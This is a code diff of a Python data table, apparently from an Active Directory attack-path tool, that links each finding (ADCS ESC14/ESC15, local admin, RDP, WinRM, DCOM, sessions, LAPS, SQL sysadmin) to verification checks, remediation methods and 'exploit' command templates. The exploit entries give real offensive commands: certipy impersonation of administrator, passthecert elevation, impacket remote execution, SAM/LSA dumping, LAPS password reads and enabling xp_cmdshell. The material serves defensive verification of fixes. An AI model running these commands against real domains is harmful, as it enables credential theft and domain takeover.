+                        "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                        "-stdout"
+                    ),
                 ),
-                (
-                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
-                    "-stdout"
+                "remove_weak_altsecurityidentities_explicit_mappings",
+                fixed_when="ADCS enumeration no longer reports the ESC14 weak-mapping exposure.",
+            ),
+            _for_methods(
+                _xw(
+                    "Check who can enrol in the feeder template, since restricting enrolment to legitimate administrators closes one path to a certificate matching the weak mapping.",
+                    "(Get-Acl \"AD:CN={template_name},CN=Certificate Templates,CN=Public Key Services,CN=Services,$cfg\").Access | Where-Object { $_.ObjectType -eq '0e10c968-78fb-11d2-90d4-00c04f79dc55' }",
                 ),
+                "restrict_enrollment_templates_feed_abuse",
             ),
         ),
+        "gaps": (
+        ),
         "exploit": (
-            _xl(
-                (
-                    "Enumerate ADCS and confirm the SAN-mapping template + weak "
-                    "altSecurityIdentities."
+            _for_methods(
+                _xl(
+                    (
+                        "Enumerate ADCS and confirm the SAN-mapping template + weak "
+                        "altSecurityIdentities."
+                    ),
+                    (
+                        "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-vulnerable -stdout"
+                    ),
                 ),
-                (
-                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-vulnerable -stdout"
-                ),
+                "remove_weak_altsecurityidentities_explicit_mappings",
             ),
-            _xl(
-                (
-                    "Where the victim has (or can be given) a weak altSecurityIdentities mapping, "
-                    "enroll and authenticate as the victim."
+            _for_methods(
+                _xl(
+                    (
+                        "Where the victim has (or can be given) a weak altSecurityIdentities mapping, "
+                        "enroll and authenticate as the victim."
+                    ),
+                    (
+                        "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-ca <ca_name> -template {template_name}\n"
+                        "certipy auth -pfx {target_identity}.pfx -dc-ip {dc_ip}"
+                    ),
                 ),
-                (
-                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-ca <ca_name> -template {template_name}\n"
-                    "certipy auth -pfx {target_identity}.pfx -dc-ip {dc_ip}"
+                "remove_weak_altsecurityidentities_explicit_mappings",
+                fixed_when="Certificates can no longer match the victim account through a weak explicit mapping.",
+            ),
+            _for_methods(
+                _xl(
+                    "The weak mapping remains in place, so any matching certificate still authenticates as the victim even when feeder template enrolment is restricted.",
+                    "certipy req {executing_principal} -ca <ca_name> -template {template_name}\ncertipy auth -pfx {target_identity}.pfx -dc-ip {dc_ip}",
                 ),
+                "restrict_enrollment_templates_feed_abuse",
             ),
         ),
         "references": (
@@ -9142,68 +9699,86 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc15": {
         "verify": (
-            _vw(
-                (
-                    "Confirm {template} is schema version 1 and allows the enrollee to supply the "
-                    "subject. Schema-Version 1 plus the ENROLLEE_SUPPLIES_SUBJECT bit (0x1) is the "
-                    "EKUwu condition."
+            _for_methods(
+                _vw(
+                    (
+                        "Confirm {template} is schema version 1 and allows the enrollee to supply the "
+                        "subject. Schema-Version 1 plus the ENROLLEE_SUPPLIES_SUBJECT bit (0x1) is the "
+                        "EKUwu condition."
+                    ),
+                    (
+                        "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
+                        "Get-ADObject -LDAPFilter '(cn={template_name})' -SearchBase \"CN=Certificate "
+                        "Templates,CN=Public Key Services,CN=Services,$cfg\" -Properties "
+                        "msPKI-Template-Schema-Version, msPKI-Certificate-Name-Flag |\n"
+                        "  Format-List cn, msPKI-Template-Schema-Version, msPKI-Certificate-Name-Flag"
+                    ),
                 ),
-                (
-                    "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-                    "Get-ADObject -LDAPFilter '(cn={template_name})' -SearchBase \"CN=Certificate "
-                    "Templates,CN=Public Key Services,CN=Services,$cfg\" -Properties "
-                    "msPKI-Template-Schema-Version, msPKI-Certificate-Name-Flag |\n"
-                    "  Format-List cn, msPKI-Template-Schema-Version, msPKI-Certificate-Name-Flag"
-                ),
+                "upgrade_schema_version_1_templates",
+                fixed_when="The template is no longer schema version 1 with the enrollee-supplies-subject flag enabled.",
             ),
-            _vl(
-                (
-                    "Read-only ADCS enumeration; confirm {template} is flagged ESC15 (no "
-                    "certificate requested)"
+            _for_methods(
+                _vl(
+                    (
+                        "Read-only ADCS enumeration; confirm {template} is flagged ESC15 (no "
+                        "certificate requested)"
+                    ),
+                    (
+                        "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
+                        "-stdout"
+                    ),
                 ),
-                (
-                    "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} -vulnerable "
-                    "-stdout"
-                ),
+                METHOD_ANY,
+                fixed_when="The template is no longer flagged as ESC15.",
             ),
         ),
         "exploit": (
-            _xl(
-                "Enumerate ADCS and confirm the V1 enrollee-supplies-subject template.",
-                (
-                    "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-vulnerable -stdout"
+            _for_methods(
+                _xl(
+                    "Enumerate ADCS and confirm the V1 enrollee-supplies-subject template.",
+                    (
+                        "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-vulnerable -stdout"
+                    ),
                 ),
+                METHOD_ANY,
             ),
-            _xl(
-                (
-                    "Method A (Schannel / Pass-the-Certificate). Request a certificate that injects "
-                    "the Client Authentication application policy and the victim's UPN, then bind to "
-                    "LDAPS with it and perform the LDAP takeover (e.g. grant DCSync)."
+            _for_methods(
+                _xl(
+                    (
+                        "Method A (Schannel / Pass-the-Certificate). Request a certificate that injects "
+                        "the Client Authentication application policy and the victim's UPN, then bind to "
+                        "LDAPS with it and perform the LDAP takeover (e.g. grant DCSync)."
+                    ),
+                    (
+                        "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-ca <ca_name> -template {template_name} -upn administrator@{domain} "
+                        "-application-policies 'Client Authentication'\n"
+                        "passthecert.py -action modify_user -crt administrator.crt -key "
+                        "administrator.key -domain {domain} -dc-ip {dc_ip} -target administrator "
+                        "-elevate"
+                    ),
                 ),
-                (
-                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-ca <ca_name> -template {template_name} -upn administrator@{domain} "
-                    "-application-policies 'Client Authentication'\n"
-                    "passthecert.py -action modify_user -crt administrator.crt -key "
-                    "administrator.key -domain {domain} -dc-ip {dc_ip} -target administrator "
-                    "-elevate"
-                ),
+                METHOD_ANY,
             ),
-            _xl(
-                (
-                    "Method B (on-behalf-of enrollment agent). Request an enrollment-agent cert, "
-                    "use it to enroll on behalf of the victim, then PKINIT."
+            _for_methods(
+                _xl(
+                    (
+                        "Method B (on-behalf-of enrollment agent). Request an enrollment-agent cert, "
+                        "use it to enroll on behalf of the victim, then PKINIT."
+                    ),
+                    (
+                        "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-ca <ca_name> -template {template_name} -application-policies 'Certificate Request "
+                        "Agent'\n"
+                        "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
+                        "-ca <ca_name> -template User -on-behalf-of '{domain}\\administrator' -pfx "
+                        "{executing_principal}.pfx\n"
+                        "certipy auth -pfx administrator.pfx -dc-ip {dc_ip}"
+                    ),
                 ),
-                (
-                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-ca <ca_name> -template {template_name} -application-policies 'Certificate Request "
-                    "Agent'\n"
-                    "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-                    "-ca <ca_name> -template User -on-behalf-of '{domain}\\administrator' -pfx "
-                    "{executing_principal}.pfx\n"
-                    "certipy auth -pfx administrator.pfx -dc-ip {dc_ip}"
-                ),
+                METHOD_ANY,
+                fixed_when="An on-behalf-of enrollment from this template no longer yields a ticket for the victim.",
             ),
         ),
         "references": (
@@ -9739,73 +10314,122 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
         ),
     },
     "adminto": {
-        "verify": (
-            _vw(
-                (
+        "verify": [
+            {
+                "platform": "windows",
+                "audience": "sysadmin",
+                "intro": (
                     "List the local Administrators group on {target} and expand nested domain "
                     "groups to see who is effectively an admin."
                 ),
-                (
+                "command": (
                     "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
                     "Get-LocalGroupMember -Group 'Administrators' }"
                 ),
-            ),
-            _vw(
-                "Trace a domain group that is nested into local Administrators via GPO.",
-                (
-                    "Get-ADGroupMember -Identity '{source_group}' -Recursive |\n"
-                    "  Select-Object name, objectClass"
+                "methods": ["remove_local_admin_grant"],
+                "fixed_when": (
+                    "The cross-tier principal is no longer in the host's local Administrators "
+                    "group."
                 ),
-            ),
-            _vl(
-                (
+            },
+            {
+                "platform": "windows",
+                "audience": "sysadmin",
+                "intro": "Trace a domain group that is nested into local Administrators via GPO.",
+                "command": "Get-ADGroupMember -Identity '{source_group}' -Recursive |\n  Select-Object name, objectClass",
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
                     "Confirm the admin relationship without dumping anything: the 'Pwn3d!' marker "
                     "is printed only when the account is a local administrator."
                 ),
-                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
-            ),
-        ),
-        "exploit": (
-            _xl(
-                (
-                    "Prove local admin by executing a command over WMI, the quieter transport "
-                    "(it logs Event 4688)."
+                "command": "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+                "methods": ["remove_local_admin_grant"],
+                "fixed_when": "The principal no longer has local administrator access on the host.",
+            },
+        ],
+        "exploit": [
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
+                    "Prove local admin by executing a command over WMI, the quieter transport (it "
+                    "logs Event 4688)."
                 ),
-                "impacket-wmiexec -k -no-pass {domain}/<user>@{target_hostname}",
-            ),
-            _xl(
-                "The same proof through an SCM service, which runs as SYSTEM and is louder (it logs Event 7045).",
-                "impacket-psexec {domain}/<user>:<password>@{target_hostname}",
-            ),
-            _xl(
-                (
+                "command": "impacket-wmiexec -k -no-pass {domain}/<user>@{target_hostname}",
+                "methods": ["remove_local_admin_grant"],
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
+                    "The same proof through an SCM service, which runs as SYSTEM and is louder "
+                    "(it logs Event 7045)."
+                ),
+                "command": "impacket-psexec {domain}/<user>:<password>@{target_hostname}",
+                "methods": ["remove_local_admin_grant"],
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
                     "Confirm admin + harvest secrets from a low-noise probe. A 'Pwn3d!' marker == "
                     "local admin."
                 ),
-                (
-                    "nxc smb {target_hostname} -u <user> -p <password> -d {domain}\n"
-                    "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --sam --lsa"
+                "command": "nxc smb {target_hostname} -u <user> -p <password> -d {domain}\nnxc smb {target_hostname} -u <user> -p <password> -d {domain} --sam --lsa",
+                "methods": ["remove_local_admin_grant"],
+                "fixed_when": (
+                    "The principal can no longer authenticate as a local administrator on the "
+                    "host."
                 ),
-            ),
-        ),
-        "references": (
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
+                    "Reducing local Administrators leaves local admin access intact if the "
+                    "cross-tier principal stays in the group. Verify whether it still "
+                    "authenticates as an administrator."
+                ),
+                "command": "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+                "methods": ["reduce_local_administrators_on_host"],
+            },
+        ],
+        "gaps": [
+            {
+                "method": "reduce_local_administrators_on_host",
+                "kind": "verify",
+                "reason": (
+                    "No single read confirms the reduced local Administrators membership. Review "
+                    "the full group against the approved list and confirm the cross-tier "
+                    "principal was removed."
+                ),
+            },
+        ],
+        "references": [
             {
                 "title": "The Hacker Recipes: Lateral Movement",
                 "url": "https://www.thehacker.recipes/ad/movement/lateral-movement",
             },
-        ),
+        ],
     },
     "canrdp": {
         "verify": (
-            _vw(
-                (
-                    "List who may log on via RDP: the local Remote Desktop Users group plus anyone "
-                    "in local Administrators."
+            _for_methods(
+                _vw(
+                    (
+                        "List who may log on via RDP: the local Remote Desktop Users group plus anyone "
+                        "in local Administrators."
+                    ),
+                    (
+                        "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                        "Get-LocalGroupMember -Group 'Remote Desktop Users' }"
+                    ),
                 ),
-                (
-                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
-                    "Get-LocalGroupMember -Group 'Remote Desktop Users' }"
-                ),
+                "remove_remote_desktop_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.verify.windows.rdp_group.fixed_when"),
             ),
             _vw(
                 "Confirm the RDP service is enabled and check whether NLA is required.",
@@ -9814,25 +10438,48 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                     "-Name fDenyTSConnections"
                 ),
             ),
-            _vl(
-                (
-                    "Non-destructive check that the account is permitted an interactive RDP logon "
-                    "(no session opened)"
+            _for_methods(
+                _vl(
+                    (
+                        "Non-destructive check that the account is permitted an interactive RDP logon "
+                        "(no session opened)"
+                    ),
+                    "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}",
                 ),
-                "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}",
+                "remove_remote_desktop_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.verify.linux.rdp_denied.fixed_when"),
             ),
         ),
+        "gaps": (
+            {
+                "method": "limit_remote_desktop_users_on_host",
+                "kind": "verify",
+                "reason": writer_pending("cross_tier_remote_session.gap.verify.limit_remote_desktop_users_on_host.reason"),
+            },
+            {
+                "method": "limit_remote_desktop_users_on_host",
+                "kind": "exploit",
+                "reason": writer_pending("cross_tier_remote_session.gap.exploit.limit_remote_desktop_users_on_host.reason"),
+            },
+        ),
         "exploit": (
-            _xl(
-                (
-                    "Confirm RDP is reachable and the account can log on interactively. 'Pwn3d!' "
-                    "== interactive logon allowed."
+            _for_methods(
+                _xl(
+                    (
+                        "Confirm RDP is reachable and the account can log on interactively. 'Pwn3d!' "
+                        "== interactive logon allowed."
+                    ),
+                    "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}",
                 ),
-                "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}",
+                "remove_remote_desktop_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.exploit.linux.rdp_logon.fixed_when"),
             ),
-            _xl(
-                "Open the session from a Linux vantage.",
-                "xfreerdp /v:{target_hostname} /u:<user> /p:<password> /d:{domain} /cert:ignore",
+            _for_methods(
+                _xl(
+                    "Open the session from a Linux vantage.",
+                    "xfreerdp /v:{target_hostname} /u:<user> /p:<password> /d:{domain} /cert:ignore",
+                ),
+                "remove_remote_desktop_grant",
             ),
         ),
         "references": (
@@ -9844,15 +10491,19 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "canpsremote": {
         "verify": (
-            _vw(
-                (
-                    "List who may connect over WinRM: the local Remote Management Users group plus "
-                    "local Administrators."
+            _for_methods(
+                _vw(
+                    (
+                        "List who may connect over WinRM: the local Remote Management Users group plus "
+                        "local Administrators."
+                    ),
+                    (
+                        "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                        "Get-LocalGroupMember -Group 'Remote Management Users' }"
+                    ),
                 ),
-                (
-                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
-                    "Get-LocalGroupMember -Group 'Remote Management Users' }"
-                ),
+                "remove_remote_management_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.verify.windows.winrm_group.fixed_when"),
             ),
             _vw(
                 "Confirm the WinRM service is listening and inspect the endpoint ACL.",
@@ -9862,26 +10513,49 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                     "-ExpandProperty Permission"
                 ),
             ),
-            _vl(
-                (
-                    "Non-destructive check that the account is permitted a WinRM session (no "
-                    "command run)"
+            _for_methods(
+                _vl(
+                    (
+                        "Non-destructive check that the account is permitted a WinRM session (no "
+                        "command run)"
+                    ),
+                    "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}",
                 ),
-                "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}",
+                "remove_remote_management_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.verify.linux.winrm_denied.fixed_when"),
             ),
         ),
+        "gaps": (
+            {
+                "method": "limit_remote_management_users_on_host",
+                "kind": "verify",
+                "reason": writer_pending("cross_tier_remote_session.gap.verify.limit_remote_management_users_on_host.reason"),
+            },
+            {
+                "method": "limit_remote_management_users_on_host",
+                "kind": "exploit",
+                "reason": writer_pending("cross_tier_remote_session.gap.exploit.limit_remote_management_users_on_host.reason"),
+            },
+        ),
         "exploit": (
-            _xl(
-                "Confirm WinRM access and command execution. 'Pwn3d!' == remote exec allowed.",
-                (
-                    "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}\n"
-                    "nxc winrm {target_hostname} -u <user> -p <password> -d {domain} -x 'whoami "
-                    "/all'"
+            _for_methods(
+                _xl(
+                    "Confirm WinRM access and command execution. 'Pwn3d!' == remote exec allowed.",
+                    (
+                        "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}\n"
+                        "nxc winrm {target_hostname} -u <user> -p <password> -d {domain} -x 'whoami "
+                        "/all'"
+                    ),
                 ),
+                "remove_remote_management_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.exploit.linux.winrm_exec.fixed_when"),
             ),
-            _xl(
-                "Open an interactive remote shell instead.",
-                "evil-winrm -i {target_hostname} -u <user> -p <password>",
+            _for_methods(
+                _xl(
+                    "Open an interactive remote shell instead.",
+                    "evil-winrm -i {target_hostname} -u <user> -p <password>",
+                ),
+                "remove_remote_management_grant",
             ),
         ),
         "references": (
@@ -9893,15 +10567,19 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "executedcom": {
         "verify": (
-            _vw(
-                (
-                    "Confirm the account is a local admin (the prerequisite) and inspect the DCOM "
-                    "launch/activation ACL on the target."
+            _for_methods(
+                _vw(
+                    (
+                        "Confirm the account is a local admin (the prerequisite) and inspect the DCOM "
+                        "launch/activation ACL on the target."
+                    ),
+                    (
+                        "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
+                        "Get-LocalGroupMember -Group 'Administrators' }"
+                    ),
                 ),
-                (
-                    "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { "
-                    "Get-LocalGroupMember -Group 'Administrators' }"
-                ),
+                "remove_distributed_com_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.verify.windows.dcom_group.fixed_when"),
             ),
             _vw(
                 (
@@ -9910,28 +10588,51 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                 ),
                 "dcomcnfg",
             ),
-            _vl(
-                (
-                    "Confirm remote code-execution reach over the target (admin marker), "
-                    "read-only. 'Pwn3d!' == exec-capable."
+            _for_methods(
+                _vl(
+                    (
+                        "Confirm remote code-execution reach over the target (admin marker), "
+                        "read-only. 'Pwn3d!' == exec-capable."
+                    ),
+                    "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
                 ),
-                "nxc smb {target_hostname} -u <user> -p <password> -d {domain}",
+                "remove_distributed_com_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.verify.linux.dcom_denied.fixed_when"),
             ),
         ),
+        "gaps": (
+            {
+                "method": "limit_distributed_com_users_on_host",
+                "kind": "verify",
+                "reason": writer_pending("cross_tier_remote_session.gap.verify.limit_distributed_com_users_on_host.reason"),
+            },
+            {
+                "method": "limit_distributed_com_users_on_host",
+                "kind": "exploit",
+                "reason": writer_pending("cross_tier_remote_session.gap.exploit.limit_distributed_com_users_on_host.reason"),
+            },
+        ),
         "exploit": (
-            _xl(
-                "Execute a command through a DCOM object on the target (admin required)",
-                (
-                    "impacket-dcomexec -object MMC20 {domain}/<user>:<password>@{target_hostname} "
-                    "'whoami'"
+            _for_methods(
+                _xl(
+                    "Execute a command through a DCOM object on the target (admin required)",
+                    (
+                        "impacket-dcomexec -object MMC20 {domain}/<user>:<password>@{target_hostname} "
+                        "'whoami'"
+                    ),
                 ),
+                "remove_distributed_com_grant",
+                fixed_when=writer_pending("cross_tier_remote_session.exploit.linux.dcom_exec.fixed_when"),
             ),
-            _xl(
-                "The same execution through the ShellWindows object, authenticating with Kerberos.",
-                (
-                    "impacket-dcomexec -object ShellWindows -k -no-pass "
-                    "{domain}/<user>@{target_hostname} 'whoami'"
+            _for_methods(
+                _xl(
+                    "The same execution through the ShellWindows object, authenticating with Kerberos.",
+                    (
+                        "impacket-dcomexec -object ShellWindows -k -no-pass "
+                        "{domain}/<user>@{target_hostname} 'whoami'"
+                    ),
                 ),
+                "remove_distributed_com_grant",
             ),
         ),
         "references": (
@@ -9943,12 +10644,16 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "hassession": {
         "verify": (
-            _vw(
-                (
-                    "List the interactive sessions on the host to confirm a higher-tier account is "
-                    "logged on."
+            _for_methods(
+                _vw(
+                    (
+                        "List the interactive sessions on the host to confirm a higher-tier account is "
+                        "logged on."
+                    ),
+                    "Invoke-Command -ComputerName {source_hostname} -ScriptBlock { query user }",
                 ),
-                "Invoke-Command -ComputerName {source_hostname} -ScriptBlock { query user }",
+                "block_privileged_logons_to_host",
+                fixed_when="No higher-tier account has an interactive session on the host.",
             ),
             _vw(
                 "Alternatively, enumerate the logon sessions and their principals.",
@@ -9958,22 +10663,47 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                     "  Select-Object Antecedent"
                 ),
             ),
-            _vl(
-                "Read-only enumeration of who is currently logged on to the host.",
-                "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
+            _for_methods(
+                _vl(
+                    "Read-only enumeration of who is currently logged on to the host.",
+                    "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
+                ),
+                "block_privileged_logons_to_host",
+                fixed_when="No higher-tier account is logged on to the host.",
             ),
         ),
+        "gaps": (
+            {
+                "method": "use_dedicated_tier_accounts_jump",
+                "kind": "verify",
+                "reason": "No single session read confirms dedicated tier accounts and jump hosts. Check the tier model and logon-restriction policy to confirm higher-tier accounts no longer log on here.",
+            },
+        ),
         "exploit": (
-            _xl(
-                "Enumerate active sessions to find which privileged user is logged on.",
-                "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
-            ),
-            _xl(
-                (
-                    "With admin on the host, register a task under that user's session to "
-                    "impersonate them (Task Scheduler RPC over SMB)"
+            _for_methods(
+                _xl(
+                    "Enumerate active sessions to find which privileged user is logged on.",
+                    "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
                 ),
-                "impacket-atexec -k -no-pass {domain}/<user>@{source_hostname} 'whoami'",
+                "block_privileged_logons_to_host",
+            ),
+            _for_methods(
+                _xl(
+                    (
+                        "With admin on the host, register a task under that user's session to "
+                        "impersonate them (Task Scheduler RPC over SMB)"
+                    ),
+                    "impacket-atexec -k -no-pass {domain}/<user>@{source_hostname} 'whoami'",
+                ),
+                "block_privileged_logons_to_host",
+                fixed_when="No higher-tier session exists on the host to steal or impersonate.",
+            ),
+            _for_methods(
+                _xl(
+                    "Until logon restrictions are enforced, dedicated tier accounts and jump hosts still allow higher-tier sessions to land here and be stolen. Check whether one is present.",
+                    "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users",
+                ),
+                "use_dedicated_tier_accounts_jump",
             ),
         ),
         "references": (
@@ -10315,41 +11045,60 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "synclapspassword": {
         "verify": (
-            _vw(
-                (
-                    "List which principals can READ the LAPS password attribute on the computer "
-                    "object: only sanctioned admins should."
+            _for_methods(
+                _vw(
+                    (
+                        "List which principals can READ the LAPS password attribute on the computer "
+                        "object: only sanctioned admins should."
+                    ),
+                    (
+                        "(Get-Acl \"AD:$((Get-ADComputer {target_identity}).DistinguishedName)\").Access "
+                        "|\n"
+                        "  Where-Object { $_.ActiveDirectoryRights -match 'ReadProperty' } |\n"
+                        "  Select-Object IdentityReference, ActiveDirectoryRights, ObjectType"
+                    ),
                 ),
-                (
-                    "(Get-Acl \"AD:$((Get-ADComputer {target_identity}).DistinguishedName)\").Access "
-                    "|\n"
-                    "  Where-Object { $_.ActiveDirectoryRights -match 'ReadProperty' } |\n"
-                    "  Select-Object IdentityReference, ActiveDirectoryRights, ObjectType"
-                ),
+                "restrict_laps_read",
+                fixed_when=writer_pending("laps_readable.verify.windows.sync_read_acl.fixed_when"),
             ),
-            _vw(
-                "Confirm the attribute is populated on the computer object.",
-                "Get-ADComputer {target_identity} -Properties ms-Mcs-AdmPwd, msLAPS-Password",
-            ),
-            _vl(
-                (
-                    "Read-only enumeration of who can read the LAPS attribute (no password "
-                    "retrieved)"
+            _for_methods(
+                _vw(
+                    "Confirm the attribute is populated on the computer object.",
+                    "Get-ADComputer {target_identity} -Properties ms-Mcs-AdmPwd, msLAPS-Password",
                 ),
-                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps",
+                "restrict_laps_read",
+                fixed_when=writer_pending("laps_readable.verify.windows.sync_attr.fixed_when"),
+            ),
+            _for_methods(
+                _vl(
+                    (
+                        "Read-only enumeration of who can read the LAPS attribute (no password "
+                        "retrieved)"
+                    ),
+                    "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps",
+                ),
+                "restrict_laps_read",
+                fixed_when=writer_pending("laps_readable.verify.linux.sync_laps.fixed_when"),
             ),
         ),
         "exploit": (
-            _xl(
-                "Read the LAPS local-admin password from the computer object (legacy LAPS)",
-                "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps",
-            ),
-            _xl(
-                "The same read as a direct query of the ms-Mcs-AdmPwd attribute.",
-                (
-                    "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
-                    "{target_identity} --attr ms-Mcs-AdmPwd"
+            _for_methods(
+                _xl(
+                    "Read the LAPS local-admin password from the computer object (legacy LAPS)",
+                    "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps",
                 ),
+                "restrict_laps_read",
+            ),
+            _for_methods(
+                _xl(
+                    "The same read as a direct query of the ms-Mcs-AdmPwd attribute.",
+                    (
+                        "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> get object "
+                        "{target_identity} --attr ms-Mcs-AdmPwd"
+                    ),
+                ),
+                "restrict_laps_read",
+                fixed_when=writer_pending("laps_readable.exploit.linux.sync_read.fixed_when"),
             ),
         ),
         "references": (
@@ -10934,17 +11683,22 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "sqladmin": {
         "verify": (
-            _vw(
-                (
-                    "List the members of the SQL sysadmin server role and the Windows principals "
-                    "mapped to sysadmin logins."
+            _for_methods(
+                _vw(
+                    (
+                        "List the members of the SQL sysadmin server role and the Windows principals "
+                        "mapped to sysadmin logins."
+                    ),
+                    (
+                        "Invoke-Sqlcmd -ServerInstance {target_hostname} -Query \"SELECT p.name, "
+                        "p.type_desc FROM sys.server_role_members r JOIN sys.server_principals p ON "
+                        "r.member_principal_id = p.principal_id WHERE r.role_principal_id = "
+                        "SUSER_ID('sysadmin');\""
+                    ),
                 ),
-                (
-                    "Invoke-Sqlcmd -ServerInstance {target_hostname} -Query \"SELECT p.name, "
-                    "p.type_desc FROM sys.server_role_members r JOIN sys.server_principals p ON "
-                    "r.member_principal_id = p.principal_id WHERE r.role_principal_id = "
-                    "SUSER_ID('sysadmin');\""
-                ),
+                "remove_sql_sysadmin_role",
+                "remove_sql_server_login",
+                fixed_when="The cross-tier principal is no longer in the SQL sysadmin role and holds no sysadmin login.",
             ),
             _vw(
                 "Confirm xp_cmdshell state.",
@@ -10953,26 +11707,35 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
                     "value_in_use FROM sys.configurations WHERE name = 'xp_cmdshell';\""
                 ),
             ),
-            _vl(
-                "Read-only check of whether the account is a SQL sysadmin (no command run)",
-                (
-                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
-                    "-command \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');\""
+            _for_methods(
+                _vl(
+                    "Read-only check of whether the account is a SQL sysadmin (no command run)",
+                    (
+                        "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                        "-command \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');\""
+                    ),
                 ),
+                "remove_sql_sysadmin_role",
+                "remove_sql_server_login",
+                fixed_when="The principal is no longer a SQL Server sysadmin.",
             ),
         ),
         "exploit": (
-            _xl(
-                (
-                    "Confirm sysadmin, then enable and use xp_cmdshell for OS execution. "
-                    "IS_SRVROLEMEMBER returns 1 for a sysadmin."
+            _for_methods(
+                _xl(
+                    (
+                        "Confirm sysadmin, then enable and use xp_cmdshell for OS execution. "
+                        "IS_SRVROLEMEMBER returns 1 for a sysadmin."
+                    ),
+                    (
+                        "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
+                        "-command \"SELECT IS_SRVROLEMEMBER('sysadmin'); "
+                        "EXEC sp_configure 'show advanced options',1; RECONFIGURE; "
+                        "EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; EXEC xp_cmdshell 'whoami';\""
+                    ),
                 ),
-                (
-                    "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
-                    "-command \"SELECT IS_SRVROLEMEMBER('sysadmin'); "
-                    "EXEC sp_configure 'show advanced options',1; RECONFIGURE; "
